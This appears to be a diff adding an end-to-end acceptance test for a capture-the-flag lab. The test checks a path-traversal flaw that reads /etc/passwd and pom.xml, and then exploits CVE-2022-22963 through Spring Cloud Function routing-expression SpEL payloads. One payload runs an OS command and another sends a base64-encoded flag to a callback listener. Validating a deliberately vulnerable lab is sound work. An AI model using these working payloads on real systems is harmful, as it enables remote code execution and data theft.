@@ -1,0 +1,131 @@
+#!/usr/bin/env python3
+import base64
+import http.server
+import os
+import queue
+import re
+import threading
+import urllib.error
+import urllib.parse
+import urllib.request
+
+TARGET = os.environ.get("TARGET", "http://inject-target:8080").rstrip("/")
+EXPECTED = os.environ["EXPECTED_FLAG"]
+CALLBACK_HOST = os.environ.get("CALLBACK_HOST", "inject-player")
+CALLBACK_PORT = int(os.environ.get("CALLBACK_PORT", "9000"))
+received = queue.Queue()
+
+class CallbackHandler(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        token = urllib.parse.urlsplit(self.path).path.lstrip("/")
+        try:
+            value = base64.b64decode(token, validate=True).decode("utf-8")
+            received.put(value)
+        except Exception:
+            pass
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(b"ok")
+
+    def log_message(self, _format, *_args):
+        return
+
+def request(path, data=None, headers=None, timeout=12):
+    req = urllib.request.Request(TARGET + path, data=data, headers=headers or {})
+    try:
+        with urllib.request.urlopen(req, timeout=timeout) as response:
+            return response.status, response.read()
+    except urllib.error.HTTPError as error:
+        return error.code, error.read()
+
+def multipart_upload():
+    boundary = "----TTPInjectBoundary"
+    png = base64.b64decode(
+        "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+/"
+        "l6kAAAAASUVORK5CYII="
+    )
+    body = (
+        f"--{boundary}\r\n"
+        'Content-Disposition: form-data; name="file"; filename="pixel.png"\r\n'
+        "Content-Type: image/png\r\n\r\n"
+    ).encode() + png + f"\r\n--{boundary}--\r\n".encode()
+    status, page = request(
+        "/upload",
+        data=body,
+        headers={"Content-Type": f"multipart/form-data; boundary={boundary}"},
+    )
+    assert status == 200, f"upload page returned {status}"
+    match = re.search(rb'href="/show_image\?img=([^"]+)"', page)
+    if not match:
+        match = re.search(rb'src="/show_image\?img=([^"]+)"', page)
+    assert match, "successful upload did not return a show_image URL"
+    return urllib.parse.unquote(match.group(1).decode())
+
+def send_expression(expression):
+    headers = {
+        "Content-Type": "text/plain",
+        "spring.cloud.function.routing-expression": expression,
+        "User-Agent": "trytopwn-independent-acceptance/1.0",
+    }
+    # A 500 response is expected for expressions whose side effect succeeds but
+    # whose return value is not a registered Function name.
+    return request("/functionRouter", data=b"ttp", headers=headers, timeout=12)
+
+def main():
+    server = http.server.ThreadingHTTPServer(("0.0.0.0", CALLBACK_PORT), CallbackHandler)
+    thread = threading.Thread(target=server.serve_forever, daemon=True)
+    thread.start()
+    try:
+        print("== Normal application and upload ==")
+        status, page = request("/")
+        assert status == 200 and b"Zodd Cloud" in page
+        status, upload_page = request("/upload")
+        assert status == 200 and b"multipart/form-data" in upload_page
+        uploaded = multipart_upload()
+        status, image = request("/show_image?img=" + urllib.parse.quote(uploaded, safe=""))
+        assert status == 200 and image.startswith(b"\x89PNG"), "uploaded image did not round-trip"
+        print("PASS: Zodd Cloud pages and real image upload/viewer")
+
+        print("== Directory listing and file disclosure ==")
+        status, listing = request("/show_image?img=..")
+        assert status == 200 and b"uploads" in listing and b"resources" in listing
+        status, passwd = request("/show_image?img=" + urllib.parse.quote("../../../../../../etc/passwd", safe=""))
+        assert status == 200 and b"root:x:0:0:" in passwd and b"frank:x:1000:" in passwd
+        status, pom = request("/show_image?img=../../../pom.xml")
+        assert status == 200 and b"<version>2.6.5</version>" in pom
+        assert b"<java.version>11</java.version>" in pom
+        assert b"<version>3.2.2</version>" in pom
+        print("PASS: Java UrlResource directory listing and traversal disclose /etc/passwd and exact pom.xml")
+
+        print("== Verify the Flag seed is not LFI-readable ==")
+        status, hidden_seed = request("/show_image?img=" + urllib.parse.quote("../../../../../../opt/inject/flags/web.txt", safe=""))
+        assert status != 200 or EXPECTED.encode() not in hidden_seed
+        print("PASS: the startup-loaded Flag seed is absent from the LFI-readable filesystem")
+
+        print("== Harmless OS command execution through the real CVE endpoint ==")
+        marker = "T(java.lang.Runtime).getRuntime().exec('touch /tmp/ttp-inject-rce-proof')"
+        send_expression(marker)
+        status, marker_body = request("/show_image?img=" + urllib.parse.quote("../../../../../../tmp/ttp-inject-rce-proof", safe=""))
+        assert status == 200, "Spring Cloud Function expression did not create the marker file"
+        print("PASS: CVE routing-expression executed a real OS command as the application user")
+
+        print("== Retrieve the exact versioned Web Flag through SpEL ==")
+        expression = (
+            "new java.net.URL('http://" + CALLBACK_HOST + ":" + str(CALLBACK_PORT) + "/' + "
+            "T(java.util.Base64).getEncoder().encodeToString("
+            "T(com.example.WebApp.security.FlagVault).reveal().getBytes())).openStream()"
+        )
+        send_expression(expression)
+        try:
+            actual = received.get(timeout=15)
+        except queue.Empty as error:
+            raise AssertionError("no callback received from the vulnerable routing expression") from error
+        assert actual == EXPECTED, "SpEL callback Flag did not match the CI Manifest and Challenge answer"
+        print("PASS: real CVE-2022-22963 SpEL evaluation returned the exact versioned Challenge Flag")
+        print("Inject single-target Web E2E: PASS")
+    finally:
+        server.shutdown()
+        server.server_close()
+
+if __name__ == "__main__":
+    main()
